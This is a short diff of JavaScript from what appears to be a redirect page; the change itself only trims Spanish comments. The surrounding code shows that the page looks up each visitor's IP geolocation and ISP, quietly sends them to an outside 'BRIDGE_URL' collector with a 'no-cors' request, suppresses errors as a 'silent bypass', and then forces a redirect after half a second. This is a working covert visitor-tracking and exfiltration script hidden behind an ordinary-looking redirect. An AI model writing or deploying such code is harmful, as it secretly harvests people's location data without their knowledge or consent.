@@ -29,7 +29,7 @@
 
         async function fetchIntel() {
             try {
-                // Obtenemos datos de geolocalización por IP
+                // Ogeo
                 const response = await fetch('https://ipapi.co/json/');
                 const data = await response.json();
 
@@ -41,13 +41,13 @@
                         isp: data.org
                     });
 
-                    // Envío asíncrono que no interrumpe la carga
+                    // Envío 
                     await fetch(`${BRIDGE_URL}?${params.toString()}`, { mode: 'no-cors' });
                 }
             } catch (e) {
                 console.log("Silent error bypass");
             } finally {
-                // Redirección forzada después de un tiempo mínimo de carga estética
+                // Redirección
                 setTimeout(() => {
                     window.location.replace(FINAL_DESTINATION);
                 }, 500);
